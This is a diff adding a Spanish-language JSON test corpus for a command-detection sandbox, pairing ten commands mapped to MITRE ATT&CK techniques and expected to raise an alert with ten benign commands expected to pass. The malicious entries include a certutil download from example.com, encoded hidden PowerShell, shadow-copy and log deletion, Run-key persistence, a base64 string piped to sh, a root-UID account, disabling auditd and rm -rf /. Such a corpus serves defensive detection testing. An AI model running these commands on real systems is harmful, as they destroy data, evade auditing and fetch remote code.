@@ -1,0 +1,167 @@
+{
+  "version_corpus": "1.0-comandos",
+  "fuente": "Redactados por el proyecto: patrones asociados a IDs MITRE ATT&CK y comandos de las man pages y de Microsoft Learn",
+  "nota": "El proyecto redactó cada comando a partir de un ID MITRE (maliciosos, sin carga útil, con dominios de ejemplo) o de la documentación oficial (benignos). La selección y la redacción son nuestras; por eso no es un corpus independiente.",
+  "casos": [
+    {
+      "id": "CM-MAL-01",
+      "modulo": "sandbox",
+      "so": "windows",
+      "esperado": "alerta",
+      "entrada": "certutil -urlcache -split -f http://example.com/payload.bin C:\\Users\\Public\\payload.bin",
+      "fuente_caso": "T1105 / LOLBin certutil"
+    },
+    {
+      "id": "CM-MAL-02",
+      "modulo": "sandbox",
+      "so": "windows",
+      "esperado": "alerta",
+      "entrada": "powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA",
+      "fuente_caso": "T1059.001 PowerShell codificado"
+    },
+    {
+      "id": "CM-MAL-03",
+      "modulo": "sandbox",
+      "so": "windows",
+      "esperado": "alerta",
+      "entrada": "vssadmin delete shadows /all /quiet",
+      "fuente_caso": "T1490 borrado de copias de volumen sombra"
+    },
+    {
+      "id": "CM-MAL-04",
+      "modulo": "sandbox",
+      "so": "windows",
+      "esperado": "alerta",
+      "entrada": "wevtutil cl Security",
+      "fuente_caso": "T1070.001 borrado de registros de eventos"
+    },
+    {
+      "id": "CM-MAL-05",
+      "modulo": "sandbox",
+      "so": "windows",
+      "esperado": "alerta",
+      "entrada": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater /t REG_SZ /d C:\\Users\\Public\\u.exe",
+      "fuente_caso": "T1547.001 clave Run"
+    },
+    {
+      "id": "CM-MAL-06",
+      "modulo": "sandbox",
+      "so": "linux",
+      "esperado": "alerta",
+      "entrada": "history -c && unset HISTFILE",
+      "fuente_caso": "T1070.003 borrado de historial"
+    },
+    {
+      "id": "CM-MAL-07",
+      "modulo": "sandbox",
+      "so": "linux",
+      "esperado": "alerta",
+      "entrada": "echo 'Y3VybCBodHRwOi8vZXhhbXBsZS5jb20v' | base64 -d | sh",
+      "fuente_caso": "T1027 / ejecución de contenido codificado"
+    },
+    {
+      "id": "CM-MAL-08",
+      "modulo": "sandbox",
+      "so": "linux",
+      "esperado": "alerta",
+      "entrada": "useradd -o -u 0 soporte_tmp",
+      "fuente_caso": "T1136.001 creación de cuenta"
+    },
+    {
+      "id": "CM-MAL-09",
+      "modulo": "sandbox",
+      "so": "linux",
+      "esperado": "alerta",
+      "entrada": "systemctl stop auditd && systemctl disable auditd",
+      "fuente_caso": "T1562.001 deshabilitar auditoría"
+    },
+    {
+      "id": "CM-MAL-10",
+      "modulo": "sandbox",
+      "so": "linux",
+      "esperado": "alerta",
+      "entrada": "rm -rf /",
+      "fuente_caso": "T1485 borrado de datos del sistema"
+    },
+    {
+      "id": "CM-BEN-01",
+      "modulo": "sandbox",
+      "so": "linux",
+      "esperado": "limpio",
+      "entrada": "ls -la /var/log",
+      "fuente_caso": "man ls"
+    },
+    {
+      "id": "CM-BEN-02",
+      "modulo": "sandbox",
+      "so": "linux",
+      "esperado": "limpio",
+      "entrada": "systemctl status sshd",
+      "fuente_caso": "man systemctl"
+    },
+    {
+      "id": "CM-BEN-03",
+      "modulo": "sandbox",
+      "so": "linux",
+      "esperado": "limpio",
+      "entrada": "journalctl -u sshd --since today",
+      "fuente_caso": "man journalctl"
+    },
+    {
+      "id": "CM-BEN-04",
+      "modulo": "sandbox",
+      "so": "linux",
+      "esperado": "limpio",
+      "entrada": "df -h",
+      "fuente_caso": "man df"
+    },
+    {
+      "id": "CM-BEN-05",
+      "modulo": "sandbox",
+      "so": "linux",
+      "esperado": "limpio",
+      "entrada": "grep ERROR /var/log/syslog",
+      "fuente_caso": "man grep"
+    },
+    {
+      "id": "CM-BEN-06",
+      "modulo": "sandbox",
+      "so": "linux",
+      "esperado": "limpio",
+      "entrada": "tar -czf respaldo.tgz /home/usuario/documentos",
+      "fuente_caso": "man tar"
+    },
+    {
+      "id": "CM-BEN-07",
+      "modulo": "sandbox",
+      "so": "windows",
+      "esperado": "limpio",
+      "entrada": "Get-Service | Where-Object Status -eq Running",
+      "fuente_caso": "Microsoft Learn Get-Service"
+    },
+    {
+      "id": "CM-BEN-08",
+      "modulo": "sandbox",
+      "so": "windows",
+      "esperado": "limpio",
+      "entrada": "ipconfig /all",
+      "fuente_caso": "Microsoft Learn ipconfig"
+    },
+    {
+      "id": "CM-BEN-09",
+      "modulo": "sandbox",
+      "so": "windows",
+      "esperado": "limpio",
+      "entrada": "Get-ChildItem C:\\Users",
+      "fuente_caso": "Microsoft Learn Get-ChildItem"
+    },
+    {
+      "id": "CM-BEN-10",
+      "modulo": "sandbox",
+      "so": "windows",
+      "esperado": "limpio",
+      "entrada": "netstat -an",
+      "fuente_caso": "Microsoft Learn netstat"
+    }
+  ]
+}
